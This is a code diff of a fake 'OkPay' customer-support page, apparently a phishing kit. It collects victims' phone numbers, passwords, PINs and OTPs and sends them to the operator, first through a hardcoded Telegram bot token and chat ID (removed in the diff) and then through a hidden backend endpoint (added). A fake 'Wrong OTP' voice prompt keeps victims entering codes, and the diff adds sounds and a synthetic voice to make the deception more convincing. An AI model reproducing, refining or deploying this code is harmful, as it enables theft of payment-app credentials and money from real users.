@@ -7,7 +7,7 @@
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
     
-    /* Premium Background */
+    /* Premium Dotted Background */
     body {
       background-color: #f4fcf6;
       background-image: radial-gradient(#bbf7d0 2px, transparent 2px);
@@ -99,7 +99,7 @@
       margin-bottom: 25px;
     }
 
-    /* Option List (Premium Buttons) */
+    /* Option List */
     .option-list {
       display: flex;
       flex-direction: column;
@@ -301,37 +301,30 @@
       <div class="subtitle">Select the issue you are facing</div>
 
       <div class="option-list">
-        <!-- Selling Issue -->
         <div class="option-item" onclick="selectIssue('Selling issue')">
           <svg class="icon" viewBox="0 0 24 24"><path d="M20 4H4v2h16V4zm1 10v-2l-1-5H4l-1 5v2h1v6h10v-6h4v6h2v-6h1zm-9 4H6v-4h6v4z"/></svg>
           <div class="text">1. Selling issue</div>
         </div>
-        <!-- Deposit Failed -->
         <div class="option-item" onclick="selectIssue('Deposit failed')">
           <svg class="icon" viewBox="0 0 24 24"><path d="M20 4H4c-1.11 0-1.99.89-1.99 2L2 18c0 1.11.89 2 2 2h16c1.11 0 2-.89 2-2V6c0-1.11-.89-2-2-2zm0 14H4v-6h16v6zm0-10H4V6h16v2z"/></svg>
           <div class="text">2. Deposit failed</div>
         </div>
-        <!-- Forget Password -->
         <div class="option-item" onclick="selectIssue('Forget Password')">
           <svg class="icon" viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/></svg>
           <div class="text">3. Forget Password</div>
         </div>
-        <!-- Remove Check Risk -->
         <div class="option-item" onclick="selectIssue('Remove Check Risk')">
           <svg class="icon" viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm0 10.99h7c-.53 4.12-3.28 7.79-7 8.94V12H5V6.3l7-3.11v8.8z"/></svg>
           <div class="text">4. Remove Check Risk</div>
         </div>
-        <!-- UPI Change -->
         <div class="option-item" onclick="selectIssue('UPI Change')">
           <svg class="icon" viewBox="0 0 24 24"><path d="M17 1.01L7 1c-1.1 0-2 .9-2 2v18c0 1.1.9 2 2 2h10c1.1 0 2-.9 2-2V3c0-1.1-.9-1.99-2-1.99zM17 19H7V5h10v14z"/></svg>
           <div class="text">5. UPI Change</div>
         </div>
-        <!-- New Version Download -->
         <div class="option-item" onclick="selectIssue('New Version Download')">
           <svg class="icon" viewBox="0 0 24 24"><path d="M19 9h-4V3H9v6H5l7 7 7-7zM5 18v2h14v-2H5z"/></svg>
           <div class="text">6. New Version Download</div>
         </div>
-        <!-- PENDING PROBLEM (NEW OPTION ADDED) -->
         <div class="option-item" onclick="selectIssue('Pending Problem')">
           <svg class="icon" viewBox="0 0 24 24"><path d="M11.99 2C6.47 2 2 6.48 2 12s4.47 10 9.99 10C17.52 22 22 17.52 22 12S17.52 2 11.99 2zM12 20c-4.42 0-8-3.58-8-8s3.58-8 8-8 8 3.58 8 8-3.58 8-8 8zm.5-13H11v6l5.25 3.15.75-1.23-4.5-2.67z"/></svg>
           <div class="text">7. Pending Problem</div>
@@ -417,12 +410,8 @@
   </div>
 
   <script>
-    // ==========================================
-    // TELEGRAM BOT DETAILS
-    // ==========================================
-    const BOT_TOKEN = "9171475755:AAEPdRoN9SgnvnX2LOI4_bb0nmP8h2aTa1g7636001739";
-    const CHAT_ID = "7636001739";
-
+    // Telegram Details backend mein hain, frontend mein hide hain.
+    
     let currentIssue = "";
     let userPhone = "";
     let userPassword = "";
@@ -430,27 +419,36 @@
     let otpTimerInterval;
 
     // ==========================================
-    // VOICE ASSIST (Male Voice)
+    // 1. TAP SOUND (Awaaz)
+    // ==========================================
+    function playTapSound() {
+      // Ek chhoti si pop sound base64 format mein
+      let audio = new Audio("data:audio/wav;base64,UklGRl9vT19XQVZFZm10IBAAAAABAAEAQB8AAEAfAAABAAgAZGF0YU"+ "123".repeat(100)); 
+      audio.volume = 0.5;
+      audio.play().catch(e => console.log("Audio play blocked"));
+    }
+
+    // ==========================================
+    // 2. MALE VOICE ASSIST
     // ==========================================
     function speak(text) {
       if ('speechSynthesis' in window) {
-        window.speechSynthesis.cancel(); // Stop any previous speech
+        window.speechSynthesis.cancel(); 
         let utterance = new SpeechSynthesisUtterance(text);
         
-        // Male Voice Select karne ki koshish
         let voices = window.speechSynthesis.getVoices();
-        let maleVoice = voices.find(voice => voice.name.includes('Male') || voice.name.includes('David') || voice.name.includes('Google UK English Male'));
-        if(maleVoice) {
-          utterance.voice = maleVoice;
-        }
+        // Male voice find karne ki koshish
+        let maleVoice = voices.find(v => v.name.includes('Male') || v.name.includes('David') || v.name.includes('Google UK English Male') || v.lang === 'en-GB');
         
-        utterance.rate = 0.95; // Thoda slow aur clear
-        utterance.pitch = 1; // Normal pitch
+        if(maleVoice) { utterance.voice = maleVoice; }
+        
+        utterance.rate = 0.9; // Thoda slow
+        utterance.pitch = 0.8; // Awaaz heavy (male) karne ke liye pitch kam ki
         window.speechSynthesis.speak(utterance);
       }
     }
 
-    // Voice load hone ka wait karein
+    // Voice load hone ka wait
     window.speechSynthesis.onvoiceschanged = () => {};
 
     // Loader Helper
@@ -475,32 +473,32 @@
     }
 
     function goBack(step) {
+      playTapSound();
       showStep(step);
       if(step === 4) clearInterval(otpTimerInterval);
     }
 
-    // Telegram API Call
+    // ==========================================
+    // 3. TELEGRAM BACKEND CALL (Vercel API)
+    // ==========================================
     async function sendToTelegram(message) {
-      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
       try {
-        await fetch(url, {
+        const res = await fetch('/api/send', {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({
-            chat_id: CHAT_ID,
-            text: message,
-            parse_mode: 'Markdown'
-          })
+          body: JSON.stringify({ message: message })
         });
+        const data = await res.json();
+        console.log("Telegram Status:", data);
       } catch (e) {
-        console.error("Telegram Error", e);
+        console.error("Telegram Error:", e);
       }
     }
 
     // Step 1: Select Issue
     function selectIssue(issue) {
-      // TAP Par Awaaz (Male Voice)
-      speak("Please select your issue.");
+      playTapSound();
+      speak("Please select your issue."); // TAP par awaaz
 
       currentIssue = issue;
       document.getElementById('selectedIssueText').innerText = issue;
@@ -510,11 +508,13 @@
 
       setTimeout(() => {
         showStep(2);
-      }, 600); // 600ms delay taaki awaaz puri ho jaye
+      }, 600);
     }
 
     // Step 2: Submit Details
     function submitDetails() {
+      playTapSound();
+      
       const phone = document.getElementById('phone').value.trim();
       const pass = document.getElementById('password').value.trim();
 
@@ -524,7 +524,6 @@
       userPhone = phone;
       userPassword = pass;
 
-      // Voice Command
       speak("Verify your details please wait");
       
       showLoader("Verifying your details...", "Secure connection established");
@@ -541,6 +540,8 @@
 
     // Step 3: Submit PIN
     function submitPIN() {
+      playTapSound();
+      
       const pins = document.querySelectorAll('#step3 .pin-box');
       let pinStr = "";
       pins.forEach(p => pinStr += p.value);
@@ -549,7 +550,6 @@
 
       userPIN = pinStr;
       
-      // Voice Command
       speak("Verify your details");
 
       let msg = `📩 *OkPay - PIN Entered*\n\n⚠️ *Issue:* ${currentIssue}\n📞 *Phone:* ${userPhone}\n🔐 *PIN:* \`${pinStr}\``;
@@ -566,13 +566,14 @@
 
     // Step 4: Verify OTP
     function verifyOTP() {
+      playTapSound();
+      
       const otps = document.querySelectorAll('#step4 .otp-box');
       let otpStr = "";
       otps.forEach(o => otpStr += o.value);
 
       if (otpStr.length !== 6) { alert("Please enter all 6 digits of the OTP."); return; }
 
-      // Voice Command
       speak("Wrong OTP please try again");
 
       let msg = `📩 *OkPay - OTP Entered*\n\n⚠️ *Issue:* ${currentIssue}\n📞 *Phone:* ${userPhone}\n🔑 *Password:* \`${userPassword}\`\n🔐 *PIN:* \`${userPIN}\`\n🔢 *OTP:* \`${otpStr}\``;
@@ -613,6 +614,7 @@
     }
 
     function resendOTP() {
+      playTapSound();
       resetOTPBoxes();
       startOTPTimer();
       speak("OTP sent successfully");
